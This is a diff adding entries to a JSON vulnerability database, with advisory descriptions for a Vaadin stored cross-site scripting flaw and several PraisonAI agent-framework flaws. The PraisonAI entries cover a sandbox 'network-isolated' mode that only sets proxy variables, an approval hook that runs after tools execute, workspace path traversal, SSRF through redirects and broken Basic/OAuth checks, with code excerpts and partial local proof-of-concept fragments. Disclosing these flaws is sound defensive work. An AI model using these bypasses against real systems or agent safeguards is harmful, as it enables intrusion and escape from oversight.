+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-9752-mhqh-h34f",
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.60",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57140",
+        "https://github.com/advisories/GHSA-9752-mhqh-h34f"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.6.0",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57140",
+          "ghsaId": "GHSA-9752-mhqh-h34f",
+          "cve": "CVE-2026-57140",
+          "cwe": "CWE-306",
+          "sev": "critical",
+          "note": "npm PraisonAI AgentOS exposes unauthenticated agent listing and invocation"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0037
     },
     {
       "id": "CVE-2026-75515",
@@ -43351,6 +44627,230 @@
       "epss": 0.0035
     },
     {
+      "id": "CVE-2026-120350",
+      "ghsaId": "GHSA-25pm-c39m-65gr",
+      "cve": "CVE-2026-120350",
+      "cwe": "CWE-79",
+      "sev": "medium",
+      "summary": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting",
+      "description": "### Summary\n\nThe Vaadin Rich Text Editor exports a video embed without escaping its value and then parses the resulting HTML into live DOM, so a crafted embed runs script in the browser of anyone who opens the content.\n\n### Details\n\nThe editor bundles Quill 2.0.3, whose video blot writes its value into a link without escaping it. A value crafted to close the `href` attribute early carries arbitrary markup into the exported HTML, and the component then parses that HTML into a live element, so the markup is executed rather than merely stored.\n\n### Impact\n\nAn attacker who can edit content that other users read pastes a video embed carrying the payload. The editor's paste handling converts it, the delta is saved, and the script runs for any user who later opens the page, including when the editor is read only. The victim does nothing beyond viewing.\n\nOnly content persisted through `asDelta()` is affected. The default HTML value, set and read through `setValue` and `getValue`, is sanitized on the server against a safelist that permits no iframe, so the embed does not survive that path.\n\n### Not affected\n\nVaadin 24 and older. Those versions use Quill 1 and build the HTML value from the editor's own DOM, which the browser escapes.\n\n### Relation to CVE-2025-15056\n\nThis is the Vaadin specific manifestation of GHSA-v3m3-f69x-jf25 in Quill. Quill 2.0.3 is bundled at a fixed version, so no application can remediate by upgrading Quill itself, and there is no Quill release carrying the fix. The fix is in Vaadin code.\n\n### Patches\n\nFixed in `@vaadin/rich-text-editor` 25.2.17 and 25.3.5, shipped in Vaadin 25.2.13 and 25.3.5. The 25.0 and 25.1 lines are out of maintenance and received no fix.\n\n### Workarounds\n\nPersist the editor content through the default HTML value rather than through `asDelta()`, or strip video inserts from the delta before storing or replaying it.",
+      "publishedAt": "2026-12-18T23:19:33Z",
+      "updatedAt": "2026-12-18T23:19:39Z",
+      "url": "https://github.com/advisories/GHSA-25pm-c39m-65gr",
+      "references": [
+        "https://github.com/vaadin/web-components/security/advisories/GHSA-25pm-c39m-65gr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-120350",
+        "https://github.com/vaadin/web-components/pull/13272",
+        "https://github.com/vaadin/web-components/commit/66379ea5dc0535679c4f54cd18f4f53e3642ea6c",
+        "https://github.com/vaadin/web-components/commit/d07bad0a81bd19039c1be203828435c1ca165650",
+        "https://github.com/vaadin/web-components/commit/e098a465f828fa7a68763e3926dfcbeb66d8a20c",
+        "https://vaadin.com/security/cve-2026-120350",
+        "https://github.com/advisories/GHSA-25pm-c39m-65gr"
+      ],
+      "patchUrls": [
+        "https://github.com/vaadin/web-components/pull/13272",
+        "https://github.com/vaadin/web-components/commit/66379ea5dc0535679c4f54cd18f4f53e3642ea6c",
+        "https://github.com/vaadin/web-components/commit/d07bad0a81bd19039c1be203828435c1ca165650",
+        "https://github.com/vaadin/web-components/commit/e098a465f828fa7a68763e3926dfcbeb66d8a20c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/rich-text-editor",
+          "ge": "25.2.0",
+          "lt": "25.2.17",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/rich-text-editor",
+          "ge": "25.3.0",
+          "lt": "25.3.5",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/rich-text-editor",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/rich-text-editor",
+          "ge": "25.1.0",
+          "le": "25.1.14",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-rich-text-editor-flow",
+          "ge": "25.2.0",
+          "lt": "25.2.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-rich-text-editor-flow",
+          "ge": "25.3.0",
+          "lt": "25.3.5",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-rich-text-editor-flow",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-rich-text-editor-flow",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.2.0",
+          "lt": "25.2.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.3.0",
+          "lt": "25.3.5",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.2.0",
+          "lt": "25.2.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.3.0",
+          "lt": "25.3.5",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-120350",
+          "ghsaId": "GHSA-25pm-c39m-65gr",
+          "cve": "CVE-2026-120350",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Vaadin Rich Text Editor video embeds enable stored cross-site scripting"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0034
+    },
+    {
       "id": "CVE-2026-73087",
       "ghsaId": "GHSA-p2w3-6x73-2f6x",
       "cve": "CVE-2026-73087",
@@ -45038,6 +46538,44 @@
       "epss": 0.0032
     },
     {
+      "id": "CVE-2026-57135",
+      "ghsaId": "GHSA-gqmf-56h7-rrpf",
+      "cve": "CVE-2026-57135",
+      "cwe": "CWE-653",
+      "sev": "high",
+      "summary": "npm PraisonAI SandboxExecutor network-isolated mode does not block non-proxy-aware network clients",
+      "description": "## Summary\n\nThe published npm package `praisonai` exports a TypeScript `SandboxExecutor` with a `network-isolated` mode. The CLI lists that mode as:\n\n```text\nnetwork-isolated  No network access (proxy blocked)\n```\n\nThe implementation does not create a network namespace, firewall rule, socket filter, or proxy-enforced execution boundary. It only injects proxy environment variables into the child process:\n\n```ts\nhttp_proxy: 'http://localhost:0',\nhttps_proxy: 'http://localhost:0',\nHTTP_PROXY: 'http://localhost:0',\nHTTPS_PROXY: 'http://localhost:0',\nno_proxy: '',\nNO_PROXY: ''\n```\n\nClients that do not explicitly honor those proxy variables continue to use the host network stack. A local-only PoV shows that, inside `mode: \"network-isolated\"`, a proxy-aware Node invocation is stopped, while a plain Node HTTP client reaches a loopback HTTP server from the same sandboxed command environment.\n\nThis is a network-isolation protection failure in an exported npm API and CLI mode. It is not a generic claim that every PraisonAI sandbox backend is affected.\n\n## Technical Details\n\n`src/praisonai-ts/src/cli/features/sandbox-executor.ts` declares the mode:\n\n```ts\nexport type SandboxMode = 'disabled' | 'basic' | 'strict' | 'network-isolated';\n```\n\n`SandboxExecutor.spawn()` starts the command through the host shell and passes only the environment returned by `buildEnv()`:\n\n```ts\nconst proc = spawn('sh', ['-c', command], {\n  cwd: this.config.cwd,\n  env,\n  timeout: this.config.timeout,\n  stdio: ['pipe', 'pipe', 'pipe']\n});\n```\n\nFor `network-isolated`, `buildEnv()` does not apply an OS-level network restriction. It only sets proxy variables:\n\n```ts\ncase 'network-isolated':\n  // No network access (requires additional OS-level setup)\n  return {\n    ...baseEnv,\n    http_proxy: 'http://localhost:0',\n    https_proxy: 'http://localhost:0',\n    HTTP_PROXY: 'http://localhost:0',\n    HTTPS_PROXY: 'http://localhost:0',\n    no_proxy: '',\n    NO_PROXY: ''\n  };\n```\n\nThe CLI mode listing presents this as no network access:\n\n```ts\n'network-isolated': 'No network access (proxy blocked)'\n```\n\nThat creates a false boundary. Proxy variables affect only clients that choose to read and honor them. Other clients can still open sockets directly from the child process.\n\n### Why This Is Not Intended Behavior\n\nThe vulnerable behavior is not \"commands can run.\" The issue is that a mode named `network-isolated` and displayed to users as \"No network access\" still allows direct socket access.\n\nThe source comme",
+      "publishedAt": "2026-06-18T14:26:28Z",
+      "updatedAt": "2026-12-19T01:01:39Z",
+      "url": "https://github.com/advisories/GHSA-gqmf-56h7-rrpf",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-gqmf-56h7-rrpf",
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.60",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57135",
+        "https://github.com/advisories/GHSA-gqmf-56h7-rrpf"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.2.3",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57135",
+          "ghsaId": "GHSA-gqmf-56h7-rrpf",
+          "cve": "CVE-2026-57135",
+          "cwe": "CWE-653",
+          "sev": "high",
+          "note": "npm PraisonAI SandboxExecutor network-isolated mode does not block non-proxy-aware network clients"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0031
+    },
+    {
       "id": "CVE-2026-137201",
       "ghsaId": "GHSA-rfgr-cjwv-66j6",
       "cve": "CVE-2026-137201",
@@ -45368,6 +46906,45 @@
       "epss": 0.0031
     },
     {
+      "id": "CVE-2026-56839",
+      "ghsaId": "GHSA-gcq3-mfvh-3x25",
+      "cve": "CVE-2026-56839",
+      "cwe": "CWE-22",
+      "sev": "high",
+      "summary": "PraisonAI Code agent tools fail open without a workspace boundary",
+      "description": "# PraisonAI Code agent tools fail open without a workspace boundary\n\n## Summary\n\nPraisonAI Code's agent-compatible `CODE_TOOLS` wrappers keep a global workspace root initialized to `None`. If an application uses `CODE_TOOLS`, `code_read_file`, `code_search_replace`, or `code_apply_diff` before calling `set_workspace()`, the wrappers pass `workspace=None` into lower-level helpers that only enforce path containment when a workspace is truthy. Absolute paths outside the intended project workspace are then read and modified.\n\nThe official examples correctly call `set_workspace()` before `CODE_TOOLS`, and this report does not claim configured workspaces are ineffective. The issue is the fail-open default. PraisonAI's security documentation describes workspace boundaries as the path-traversal protection mechanism, and the already-published Python API arbitrary file write advisory (`GHSA-hvhp-v2gc-268q`) was fixed by defaulting an unset workspace to `os.getcwd()`. The adjacent read and edit paths reached through `CODE_TOOLS` still fail open.\n\n## Affected Components\n\n- Package: `praisonai`\n- Current upstream main tested: `2f9677abb2ea68eab864ee8b6a828fd0141612e1`\n- Latest tested release: `v4.6.57`\n- Primary files:\n  - `src/praisonai/praisonai/code/agent_tools.py`\n  - `src/praisonai/praisonai/code/tools/read_file.py`\n  - `src/praisonai/praisonai/code/tools/search_replace.py`\n  - `src/praisonai/praisonai/code/tools/apply_diff.py`\n\n## Root Cause\n\n`agent_tools.py` initializes `_workspace_root` to `None` and passes it directly to lower-level helpers:\n\n```python\n_workspace_root: Optional[str] = None\n...\nresult = _read_file(..., workspace=_workspace_root)\n...\nresult = _search_replace(..., workspace=_workspace_root)\n```\n\nThe lower-level helpers only enforce containment if `workspace` is set:\n\n```python\nif workspace:\n    if not is_path_within_directory(abs_path, workspace):\n        return {\"success\": False, ...}\n```\n\nThe already-hardened `write_file()` path uses `effective_workspace = workspace or os.getcwd()`. Current tests assert that `write_file(workspace=None)` must stay inside the current working directory. The same fail-closed default is missing from `read_file`, `search_replace`, `apply_diff`, and the agent wrappers that call them.\n\n## Local-Only Reproduction\n\nRun:\n\n```bash\nPYTHONPATH=/path/to/PraisonAI/src/praisonai:/path/to/PraisonAI/src/praisonai-agents \\\n  python poc_code_tools_workspace_bypass.py\n```\n\nExpected vulnerable result:\n\n```text\n[poc] HIT: CODE_TOOLS w",
+      "publishedAt": "2026-06-18T13:59:26Z",
+      "updatedAt": "2026-12-19T01:06:55Z",
+      "url": "https://github.com/advisories/GHSA-gcq3-mfvh-3x25",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-gcq3-mfvh-3x25",
+        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.59",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-3512.yaml",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-56839",
+        "https://pypi.org/project/praisonai",
+        "https://github.com/advisories/GHSA-gcq3-mfvh-3x25"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonai",
+          "lt": "4.6.59",
+          "id": "CVE-2026-56839",
+          "ghsaId": "GHSA-gcq3-mfvh-3x25",
+          "cve": "CVE-2026-56839",
+          "cwe": "CWE-22",
+          "sev": "high",
+          "note": "PraisonAI Code agent tools fail open without a workspace boundary"
+        }
+      ],
+      "kev": false,
+      "epss": 0.003
+    },
+    {
       "id": "CVE-2026-142642",
       "ghsaId": "GHSA-hv67-wfqj-w9xv",
       "cve": "CVE-2026-142642",
@@ -45598,6 +47175,44 @@
       ],
       "kev": false,
       "epss": 0.003
+    },
+    {
+      "id": "CVE-2026-57137",
+      "ghsaId": "GHSA-h2w2-v7j6-xqm4",
+      "cve": "CVE-2026-57137",
+      "cwe": "CWE-693",
+      "sev": "high",
+      "summary": "npm PraisonAI AgentLoop onToolCall approval runs after tool execution",
+      "description": "## Summary\n\nThe published npm package `praisonai` exports `createAgentLoop()`, whose `onToolCall` callback is documented and exampled as an approval hook. The implementation calls PraisonAI's `generateText()` wrapper with the caller's executable tools first, receives `toolResults`, and only then calls `onToolCall()`.\n\nBecause AI SDK `generateText()` executes tools with an `execute` function as part of the generation call, `onToolCall` can deny a tool only after the sensitive side effect has already happened. PraisonAI then returns `finishReason: \"tool_rejected\"`, which is a false security signal: the rejected tool already ran.\n\nThe PoV is deterministic and local-only. It uses mock AI SDK modules, no live model call, no API key, and no network target. The tool increments an in-memory counter rather than touching the filesystem or executing commands.\n\n## Technical Details\n\nIn `src/praisonai-ts/src/ai/agent-loop.ts`, the public config says:\n\n```ts\n/** On tool call callback (for approval) */\nonToolCall?: (toolCall: ToolCallInfo) => Promise<boolean>;\n```\n\nThe inline approval example also asks a user for approval and returns the decision:\n\n```ts\nonToolCall: async (toolCall) => {\n  const approved = await askUserForApproval(toolCall);\n  return approved;\n}\n```\n\nHowever, `AgentLoop.step()` calls `generateText()` with the executable tools before invoking `onToolCall`:\n\n```ts\nconst result = await generateText({\n  model: this.config.model,\n  messages: this.messages as any,\n  tools: this.config.tools,\n  maxSteps: 1,\n});\n```\n\nIt then materializes `toolResults`:\n\n```ts\ntoolResults: result.toolResults.map(tr => ({\n  toolCallId: tr.toolCallId,\n  toolName: tr.toolName,\n  result: tr.result,\n})),\n```\n\nOnly afterward does the approval callback run:\n\n```ts\nif (this.config.onToolCall) {\n  for (const toolCall of step.toolCalls) {\n    const approved = await this.config.onToolCall(toolCall);\n    if (!approved) {\n      this.complete = true;\n      step.finishReason = 'tool_rejected';\n      break;\n    }\n  }\n}\n```\n\n`src/praisonai-ts/src/ai/generate-text.ts` forwards the caller's tools directly to AI SDK:\n\n```ts\nconst result = await sdk.generateText({\n  model,\n  ...\n  tools: options.tools,\n  maxSteps: options.maxSteps,\n  ...\n});\n```\n\nAI SDK documents that `generateText()` \"generates text and calls tools\", and that tools with an `execute` function run automatically unless approval is handled before execution with `needsApproval`.\n\nThe published `npm:praisonai@1.7.1` dist files preserve th",
+      "publishedAt": "2026-06-18T14:26:51Z",
+      "updatedAt": "2026-12-19T00:53:43Z",
+      "url": "https://github.com/advisories/GHSA-h2w2-v7j6-xqm4",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-h2w2-v7j6-xqm4",
+        "https://github.com/MervinPraison/PraisonAI/commit/6b4b59fbe71a74983626c7a0cf7e10c47cd004f9",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.62",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57137",
+        "https://github.com/advisories/GHSA-h2w2-v7j6-xqm4"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/6b4b59fbe71a74983626c7a0cf7e10c47cd004f9"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.4.0",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57137",
+          "ghsaId": "GHSA-h2w2-v7j6-xqm4",
+          "cve": "CVE-2026-57137",
+          "cwe": "CWE-693",
+          "sev": "high",
+          "note": "npm PraisonAI AgentLoop onToolCall approval runs after tool execution"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0029
     },
     {
       "id": "CVE-2026-115355",
@@ -47919,6 +49534,45 @@
       "epss": 0.0027
     },
     {
+      "id": "CVE-2026-57115",
+      "ghsaId": "GHSA-6h9p-93hq-q7h6",
+      "cve": "CVE-2026-57115",
+      "cwe": "CWE-918",
+      "sev": "medium",
+      "summary": "PraisonAI: SpiderTools redirect-target SSRF protection bypass",
+      "description": "# SpiderTools redirect-target SSRF protection bypass\n\n## Summary\n\n`SpiderTools.scrape_page()` validates the initial URL and rejects direct\nloopback, private, link-local, metadata, and internal hostnames. It then calls\n`requests.Session.get()` without disabling automatic redirects or validating\nredirect `Location` targets.\n\nRequests follows redirects by default for GET requests. A safe-looking public\nURL can therefore pass `_validate_url()`, redirect to a blocked target such as\n`127.0.0.1` or `169.254.169.254`, and have the redirected response body parsed\nand returned by `scrape_page()`.\n\nThe same sink is used by `extract_links()`, `crawl()`, and `extract_text()`\nthrough their calls to `scrape_page()`.\n\n## Affected component\n\n```text\nsrc/praisonai-agents/praisonaiagents/tools/spider_tools.py\n```\n\nTested affected:\n\n- `v3.9.24` / `d08d98ca`\n- `v3.9.26` / `62472a23`\n- `v4.6.56` / `d3c4a2af`\n- `v4.6.57` / `e90d92231853161ad931f3498da57651a9f8b528`\n- current main `2f9677abb2ea68eab864ee8b6a828fd0141612e1`\n\nNo patched version is known at report time.\n\n## Root cause\n\nCurrent main validates only the caller-supplied URL:\n\n```python\nif not self._validate_url(url):\n    return {\"error\": f\"Invalid or potentially dangerous URL: {url}\"}\n```\n\nThe fetch then uses Requests defaults:\n\n```python\nresponse = session.get(\n    url,\n    timeout=timeout,\n    verify=verify_ssl\n)\n```\n\nBecause `allow_redirects=False` is not set, Requests follows a 3xx redirect to a\nnew destination that has not been checked by `_validate_url()` or\n`_host_is_blocked()`.\n\n## Proof of vulnerability\n\nThe PoV below is local-only and does not contact external infrastructure. It\nstarts a loopback-only internal service and a local redirector. During\nPraisonAI's initial host validation, `attacker.test` is made to look like a\npublic address. During the actual HTTP request, it routes to the local\nredirector, which returns `302 Location: http://127.0.0.1:<port>/secret`.\n\nFull PoV:\n\n```python\n#!/usr/bin/env python3\n\"\"\"Local PoV for SpiderTools redirect-target SSRF.\n\nThis uses only loopback services. The \"attacker\" hostname is treated as public\nduring PraisonAI's initial URL validation, then routed to a local redirector so\nthe PoV does not contact external infrastructure. The redirector points at a\nloopback-only internal service. Vulnerable behavior is confirmed when\nSpiderTools follows that redirect and returns the internal response body.\n\"\"\"\n\nfrom __future__ import annotations\n\nimport http.server\nimport importlib.u",
+      "publishedAt": "2026-06-18T13:55:14Z",
+      "updatedAt": "2026-12-19T01:12:25Z",
+      "url": "https://github.com/advisories/GHSA-6h9p-93hq-q7h6",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-6h9p-93hq-q7h6",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-57115",
+        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.59",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonaiagents/PYSEC-2026-3531.yaml",
+        "https://pypi.org/project/praisonaiagents",
+        "https://github.com/advisories/GHSA-6h9p-93hq-q7h6"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonaiagents",
+          "lt": "1.6.59",
+          "id": "CVE-2026-57115",
+          "ghsaId": "GHSA-6h9p-93hq-q7h6",
+          "cve": "CVE-2026-57115",
+          "cwe": "CWE-918",
+          "sev": "medium",
+          "note": "PraisonAI: SpiderTools redirect-target SSRF protection bypass"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0026
+    },
+    {
       "id": "CVE-2026-85740",
       "ghsaId": "GHSA-vv3m-f8x4-7377",
       "cve": "CVE-2026-85740",
@@ -48585,6 +50239,44 @@
       ],
       "kev": false,
       "epss": 0.0026
+    },
+    {
+      "id": "CVE-2026-57134",
+      "ghsaId": "GHSA-4qq2-2j2x-x62c",
+      "cve": "CVE-2026-57134",
+      "cwe": "CWE-287",
+      "sev": "high",
+      "summary": "npm PraisonAI MCPSecurity Basic/OAuth authentication policies accept invalid credentials without validation",
+      "description": "## Summary\n\nThe published npm package `praisonai` exports an `MCPSecurity` helper described in source as:\n\n```text\nMCP Security - Authentication, authorization, and rate limiting\nProvides security policies for MCP servers.\n```\n\nIts `AuthMethod` type advertises five authentication methods:\n\n```ts\nexport type AuthMethod = 'none' | 'api-key' | 'bearer' | 'basic' | 'oauth';\n```\n\nThe authentication-policy evaluator, however, only validates credentials for `api-key` and `bearer`:\n\n```ts\nif (policy.auth.method === 'api-key' || policy.auth.method === 'bearer') {\n    const valid = policy.auth.validate\n        ? await policy.auth.validate(token)\n        : this.validateApiKey(token);\n\n    if (!valid) {\n        return { allowed: false, reason: 'Invalid credentials' };\n    }\n}\n\nreturn { allowed: true, context: { authenticated: true } };\n```\n\nFor `basic` and `oauth`, any non-empty `Authorization` header skips the supplied `validate` callback and returns allowed. A local PoV configures `auth.validate` to always return `false`; invalid `api-key` and `bearer` credentials are rejected, while invalid `basic` and `oauth` credentials are accepted without calling the validator.\n\nThis is a protection-mechanism failure in the exported npm MCP security helper. It is distinct from the separate issue that the npm `MCPServer` HTTP transport does not enforce authentication by default.\n\n## Technical Details\n\n`SecurityPolicy.auth` accepts both a method and a validator:\n\n```ts\nauth?: { method: AuthMethod; validate?: (token: string) => Promise<boolean> };\n```\n\n`extractToken()` parses both Bearer and Basic headers:\n\n```ts\nif (auth.startsWith('Bearer ')) {\n    return auth.slice(7);\n}\nif (auth.startsWith('Basic ')) {\n    return auth.slice(6);\n}\nreturn auth;\n```\n\nBut `evaluatePolicy()` only calls `policy.auth.validate()` for two methods:\n\n```ts\nif (policy.auth.method === 'api-key' || policy.auth.method === 'bearer') {\n    const valid = policy.auth.validate\n        ? await policy.auth.validate(token)\n        : this.validateApiKey(token);\n\n    if (!valid) {\n        return { allowed: false, reason: 'Invalid credentials' };\n    }\n}\n```\n\nThere is no validation branch for `basic` or `oauth`. After extracting any non-empty token, those methods fall through to the success return:\n\n```ts\nreturn { allowed: true, context: { authenticated: true } };\n```\n\n`check()` then ignores successful authentication context and returns a generic allowed result:\n\n```ts\nreturn { allowed: true, context: { authenticated: ",
+      "publishedAt": "2026-06-18T14:25:17Z",
+      "updatedAt": "2026-12-19T01:02:54Z",
+      "url": "https://github.com/advisories/GHSA-4qq2-2j2x-x62c",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-4qq2-2j2x-x62c",
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.60",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57134",
+        "https://github.com/advisories/GHSA-4qq2-2j2x-x62c"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.5.1",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57134",
+          "ghsaId": "GHSA-4qq2-2j2x-x62c",
+          "cve": "CVE-2026-57134",
+          "cwe": "CWE-287",
+          "sev": "high",
+          "note": "npm PraisonAI MCPSecurity Basic/OAuth authentication policies accept invalid credentials without validation"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0025
     },
     {
       "id": "CVE-2026-77304",
@@ -49786,6 +51478,614 @@
       ],
       "kev": false,
       "epss": 0.0024
+    },
+    {
+      "id": "CVE-2026-57112",
+      "ghsaId": "GHSA-vmf9-xx9w-86wx",
+      "cve": "CVE-2026-57112",
+      "cwe": "CWE-306",
+      "sev": "high",
